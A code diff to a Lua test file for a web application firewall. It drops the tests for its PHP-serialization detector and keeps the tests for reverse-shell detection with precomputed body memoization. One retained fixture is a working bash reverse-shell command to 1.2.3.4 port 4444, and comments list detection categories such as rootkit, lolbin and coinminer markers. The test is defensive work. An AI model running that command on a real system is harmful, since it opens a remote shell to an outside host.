@@ -1,9 +1,6 @@
 -- Tests for the per-request memoization threaded into the args/body detectors
--- (audit F58 + F59).
+-- (audit F59; F58's were the query rules', which have no Lua any more).
 --
--- F58: detect_cmd_param_key/cmd_payload/debug_toggles/php_serialize/bad_utf8 each
---      recomputed normalize(cap(args,max_scan_len)); they now accept a precomputed
---      _na (the shared get_norm_args() memo) and use it instead.
 -- F59: detect_reverse_shell + search_rce_markers (persistence/rootkit/lolbin/
 --      coinminer) each rebuilt lower(cap(body,max_scan_len)); they now accept a
 --      precomputed _bl (the shared get_body_lc() memo).
@@ -37,29 +34,6 @@ local function check(cond, msg)
   io.stderr:write("FAIL: " .. msg .. "\n")
 end
 
--- ── F58: detect_php_serialize — precomputed _na avoids the redundant normalize ─
--- (the spy normalize lowercases, so the precomputed value below matches what the
--- fallback would produce → identical detection).
-local SER_ARG = 'O:8:"stdClass":1:{}'
-local SER_NA  = string.lower(SER_ARG) -- what normalize(cap(SER_ARG)) yields
-
-norm_calls = 0
-check(det.detect_php_serialize(SER_ARG) == "SER_O_PLAIN",
-      "F58: detect_php_serialize fallback still detects the object marker")
-check(norm_calls >= 1, "F58: fallback path normalizes the args")
-
-norm_calls = 0
-check(det.detect_php_serialize(SER_ARG, SER_NA) == "SER_O_PLAIN",
-      "F58: precomputed _na yields the identical result")
-check(norm_calls == 0, "F58: precomputed _na avoids the redundant normalize (got " .. norm_calls .. ")")
-
--- A benign arg is a negative in both forms.
-norm_calls = 0
-check(det.detect_php_serialize("q=hello") == nil, "F58: benign arg -> nil (fallback)")
-norm_calls = 0
-check(det.detect_php_serialize("q=hello", "q=hello") == nil, "F58: benign arg -> nil (precomputed)")
-check(norm_calls == 0, "F58: precomputed _na skips normalize on the benign path too")
-
 -- ── F59a: detect_reverse_shell (inline body-lower) respects _bl ───────────────
 local RS_BODY = "bash -i >& /dev/tcp/1.2.3.4/4444 0>&1"
 
@@ -86,4 +60,4 @@ if fails > 0 then
   io.stderr:write("\n" .. fails .. " test(s) failed in cfm_waf_memo_test.lua\n")
   os.exit(1)
 end
-io.stdout:write("ok: WAF per-request args/body memoization (F58 + F59)\n")
+io.stdout:write("ok: WAF per-request args/body memoization (F59)\n")
